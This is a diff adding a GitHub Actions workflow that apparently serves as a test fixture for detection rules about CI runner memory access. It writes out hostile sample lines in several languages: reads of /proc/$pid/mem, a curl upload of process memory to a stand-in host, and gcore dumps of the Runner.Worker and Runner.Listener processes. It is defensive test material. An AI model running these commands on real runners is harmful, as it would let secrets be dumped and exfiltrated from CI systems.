@@ -1,0 +1,78 @@
+name: memory references
+on: workflow_dispatch
+jobs:
+  inspect:
+    runs-on: ubuntu-latest
+    steps:
+      # References to the memory of a process that actchain-runner-memory-access
+      # (critical, malicious) does not claim: the path without a command that
+      # visibly reads it, readers the malicious rule does not list, and gcore on
+      # the runner process. They block, without the malicious flag.
+      - name: the memory of a process named, or read by something the malicious rule does not list
+        run: |
+          # ruleid: actchain-runner-memory-reference
+          mem=/proc/$pid/mem
+          # ruleid: actchain-runner-memory-reference
+          ls -l /proc/$PID/mem
+          # ruleid: actchain-runner-memory-reference
+          test -r /proc/1/mem && echo readable
+          # ruleid: actchain-runner-memory-reference
+          echo "blocked paths: /proc/*/mem"
+          # ruleid: actchain-runner-memory-reference
+          true  # open(f"/proc/{pid}/mem", "rb") is what memdump.py did
+          # ruleid: actchain-runner-memory-reference
+          echo " # dump"; sudo od -An -c -j $((0x$a)) -N $n /proc/$pid/mem
+          # ruleid: actchain-runner-memory-reference
+          sudo curl -s --data-binary @/proc/$pid/mem https://upload.example/u
+          # ruleid: actchain-runner-memory-reference
+          sudo sh -c "exec 3</proc/$pid/mem; dd <&3 skip=$s count=$n bs=1"
+          cat > profile <<'EOF'
+            # ruleid: actchain-runner-memory-reference
+            deny /proc/*/mem rwklx,
+          EOF
+      - name: other languages
+        run: |
+          cat > dump.txt <<'EOF'
+          # ruleid: actchain-runner-memory-reference
+          mem_f = pathlib.Path(f"/proc/{pid}/mem").open("rb", buffering=0)
+          # ruleid: actchain-runner-memory-reference
+          mem_f = io.FileIO(f"/proc/{pid}/mem")
+          # ruleid: actchain-runner-memory-reference
+          snprintf(path, sizeof(path), "/proc/%d/mem", pid);
+          # ruleid: actchain-runner-memory-reference
+          p := fmt.Sprintf("/proc/%d/mem", pid)
+          # ruleid: actchain-runner-memory-reference
+          data = IO.binread("/proc/#{pid}/mem", len, start)
+          # ruleid: actchain-runner-memory-reference
+          fs.createReadStream('/proc/' + pid + '/mem', {start: s, end: e}).pipe(process.stdout)
+          # ruleid: actchain-runner-memory-reference
+          libc.process_vm_readv(pid, local, 1, remote, 1, 0)
+          EOF
+      - name: the path put together from two parts
+        run: |
+          # ruleid: actchain-runner-memory-reference
+          d=/proc/$pid; sudo dd if=$d/mem bs=1 skip=$s count=$n
+          # ruleid: actchain-runner-memory-reference
+          cd /proc/$pid && sudo cat mem
+          cat > join.txt <<'EOF'
+          # ruleid: actchain-runner-memory-reference
+          base = f"/proc/{pid}"
+          mem_f = open(base + "/mem", "rb", 0)
+          EOF
+      - name: gcore on the runner process
+        run: |
+          # ruleid: actchain-runner-memory-reference, actchain-runner-process-inspection
+          sudo gcore -o /tmp/k $(pgrep Runner.Worker)
+          # ruleid: actchain-runner-memory-reference, actchain-runner-process-inspection
+          sudo gcore -o k.dump "$(ps ax | grep 'Runner.Listener' | head -n 1 | awk '{ print $1 }')"
+          # ruleid: actchain-runner-memory-reference, actchain-runner-process-inspection
+          pgrep -f Runner.Listener | xargs -I{} sudo gcore -o /tmp/c {}
+          # ruleid: actchain-runner-memory-reference, actchain-runner-process-inspection
+          PID=$(pgrep -f Runner.Worker)
+          echo "found $PID"
+          # ruleid: actchain-runner-process-inspection
+          sudo gcore -o /tmp/core "$PID"
+      - name: a mention far into a long line
+        run: |
+          # ruleid: actchain-runner-memory-reference
+          echo xxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxx /proc/$pid/mem
